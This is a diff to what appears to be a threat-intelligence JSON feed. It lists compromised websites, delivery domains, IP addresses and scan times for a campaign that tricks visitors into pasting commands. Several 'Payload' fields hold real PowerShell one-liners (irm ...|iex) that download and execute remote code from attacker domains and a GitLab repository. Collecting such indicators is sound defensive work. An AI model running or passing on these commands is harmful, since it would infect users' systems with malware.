@@ -1,5 +1,71 @@
 [
   {
+    "UrlDomain": "intuitiveuae.org",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "72.60.218.221"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/45553376c9681e4e",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=add3164684f61d651fbec01a02f605ce6eb0fcb89f2a5c9a&amp;_v=29933299",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/45553376c9681e4e'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/45553376c9681e4e"
+    ],
+    "ReportId": "cmx2itw080jug0omlr5vpdh07",
+    "ScannedAt": "2026-11-30T00:19:46.933000+00:00"
+  },
+  {
+    "UrlDomain": "zofia.co.za",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "197.221.14.63"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2iqjhj0jod0oml7rjigsyi",
+    "ScannedAt": "2026-11-30T00:17:10.756000+00:00"
+  },
+  {
+    "UrlDomain": "performanceadvisorygroup.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "50.87.197.86"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
+    ],
+    "ReportId": "cmx2ildup0jfe0omlyunrstiu",
+    "ScannedAt": "2026-11-30T00:13:10.155000+00:00"
+  },
+  {
     "UrlDomain": "www.shahajada-al-mursalin.rf.gd",
     "DeliveryUrl": [
       "cosmical2049.com"
@@ -7236,61 +7302,5 @@
     ],
     "ReportId": "cmwr4m1rl2b0o0omlqujsc9z5",
     "ScannedAt": "2026-11-22T00:56:18.622000+00:00"
-  },
-  {
-    "UrlDomain": "cursosesferaquantica.com.br",
-    "DeliveryUrl": [
-      "img-codes-cloude.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "93.127.179.58"
-    ],
-    "Related": [
-      {
-        "Value": "https://img-codes-cloude.info/2a045945bf71a565",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=e10ef8de19605c32100e813253d3d24e5d4bc2d679abf1a5&amp;_v=29921786",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=e10ef8de1",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=e10ef8de19605c32100e813253d3d24e5d4bc2d679abf1a5&_v=29921786",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'img-codes-cloude[.]info/2a045945bf71a565'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://img-codes-cloude.info/2a045945bf71a565"
-    ],
-    "ReportId": "cmwr3jq8o2aa40oml2lcavt5m",
-    "ScannedAt": "2026-11-22T00:26:30.760000+00:00"
-  },
-  {
-    "UrlDomain": "www.prenursingsmarter.com",
-    "DeliveryUrl": [
-      "img-codes-cloude.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "35.227.26.162"
-    ],
-    "Related": [
-      {
-        "Value": "https://img-codes-cloude.info/8db6c20bbab6276e",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'img-codes-cloude[.]info/8db6c20bbab6276e'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://img-codes-cloude.info/8db6c20bbab6276e"
-    ],
-    "ReportId": "cmwr2ypwb29gj0omlf48po5rs",
-    "ScannedAt": "2026-11-22T00:10:10.523000+00:00"
   }
 ]
